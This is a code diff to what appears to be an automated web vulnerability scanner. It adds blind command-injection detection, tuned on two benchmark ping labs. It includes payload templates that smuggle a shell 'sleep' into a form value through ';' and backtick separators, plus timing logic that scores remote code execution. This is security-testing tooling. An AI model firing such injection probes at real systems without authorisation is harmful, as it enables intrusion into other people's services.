@@ -103,6 +103,111 @@ def metachar_payloads(baseline: str, marker: str) -> list[str]:
     ]
 
 
+#: Blind command injection: the command runs and its output is thrown away. Measured on
+#: XBEN-037 and XBEN-045, two ping tools that differ in their filters and in how they
+#: summarise the output, but agree in discarding it: `127.0.0.1; echo <marker>` returns a
+#: body containing the marker *because the form value is echoed back*, and nothing else
+#: changes. The reflection guard in `execution_output_signal` correctly refuses that - and
+#: with it, the class, since there is no output channel left to read.
+#:
+#: Delay is the channel that remains, and the pair below is what makes it evidence rather
+#: than a guess: the two arms carry the *same* separator and the same text, differing only
+#: in the number of seconds. An endpoint that merely reflects its input cannot tell them
+#: apart; one that pauses for the larger number has interpreted it, which is execution.
+#: Measured: baseline 1.03s, `; sleep 0` 1.02s, `; sleep 5` 6.04s, and 6.07s on a repeat.
+_SLEEP_SECONDS = 5
+#: Separators worth the request. `;` reaches both labs - XBEN-045 filters `< > | &` and lets
+#: `;` through - and the other two cover shells and filters that treat `;` specially.
+#: Two, not three: each costs a request at every injection point that reaches this stage, and
+#: `&&` earns little next to `;` because a filter that blocks one almost always blocks the
+#: other - XBEN-045 rejects `< > | &` and lets `;` through. Backtick covers the opposite case.
+_TIMING_SEPARATORS: tuple[tuple[str, str], ...] = (
+    ("semicolon", "{base}; sleep {sec}"),
+    ("backtick", "{base}`sleep {sec}`"),
+)
+#: A delay counts only if most of the requested seconds actually arrived. 0.6 leaves room for
+#: a slow app and still cannot be reached by jitter on a sub-second baseline.
+_DELAY_FRACTION = 0.6
+
+
+def timing_payload(baseline: str, separator: str, seconds: int) -> str:
+    """The payload for one separator at one duration; `seconds=0` is the paired control."""
+    template = dict(_TIMING_SEPARATORS)[separator]
+    return template.format(base=baseline or "1", sec=seconds)
+
+
+def timing_separators() -> tuple[str, ...]:
+    return tuple(name for name, _ in _TIMING_SEPARATORS)
+
+
+def sleep_seconds() -> int:
+    return _SLEEP_SECONDS
+
+
+def delay_is_interesting(elapsed: float, reference: float) -> bool:
+    """Worth spending the confirming arms on: this request took about the sleep longer."""
+    return elapsed - reference >= _SLEEP_SECONDS * _DELAY_FRACTION
+
+
+def blind_timing_signal(
+    *,
+    separator: str,
+    fast: tuple[float, float],
+    slow: tuple[float, float],
+    no_separator: float | None,
+    baseline: float,
+) -> dict[str, Any] | None:
+    """Score the paired-duration test. ``None`` unless every arm holds.
+
+    ``fast`` and ``slow`` are two measurements each of ``sleep 0`` and ``sleep N`` through the
+    same separator. Requiring both pairs keeps a single slow response from confirming, and
+    comparing like with like means the endpoint's own latency - a ping tool spends a second
+    before it answers anything - cancels out instead of having to be modelled.
+    """
+    threshold = _SLEEP_SECONDS * _DELAY_FRACTION
+    slowest_fast = max(fast)
+    fastest_slow = min(slow)
+    if fastest_slow - slowest_fast < threshold:
+        return None
+    if slowest_fast - baseline >= threshold:
+        # The `sleep 0` arm is itself delayed, so the delay is not coming from the duration
+        # and this endpoint is simply slow for anything carrying a separator.
+        return None
+    if no_separator is not None and no_separator - slowest_fast >= threshold:
+        # The same text without a separator delays just as much, so nothing was executed as a
+        # command - the value is being used in a way that is slow regardless.
+        return None
+    return {
+        "vuln_class": "RCE",
+        "status": CONFIRMED,
+        "confidence": 0.85,
+        "rationale": (
+            f"The value reaches a shell: through a {separator} separator, `sleep "
+            f"{_SLEEP_SECONDS}` delayed the response by "
+            f"{fastest_slow - slowest_fast:.1f}s over the identical request carrying `sleep 0` "
+            f"({slowest_fast:.1f}s), twice, while the same text without the separator did not. "
+            "The command's output is never returned by this endpoint, so delay is the only "
+            "channel, and an endpoint that merely echoed the value could not distinguish the "
+            "two durations."
+        ),
+        "signals": [
+            f"timing_separator:{separator}",
+            f"sleep_seconds:{_SLEEP_SECONDS}",
+            f"delay_sec:{fastest_slow - slowest_fast:.1f}",
+        ],
+        "source": "command_injection",
+        "proof": {
+            "stage": "blind_timing",
+            "separator": separator,
+            "sleep_seconds": _SLEEP_SECONDS,
+            "baseline_sec": round(baseline, 2),
+            "sleep_zero_sec": [round(value, 2) for value in fast],
+            "sleep_n_sec": [round(value, 2) for value in slow],
+            "no_separator_sec": None if no_separator is None else round(no_separator, 2),
+        },
+    }
+
+
 def _reflection_count(body: str, payload: str, marker: str) -> int:
     """How many times the response echoes the payload rather than executes it.
 
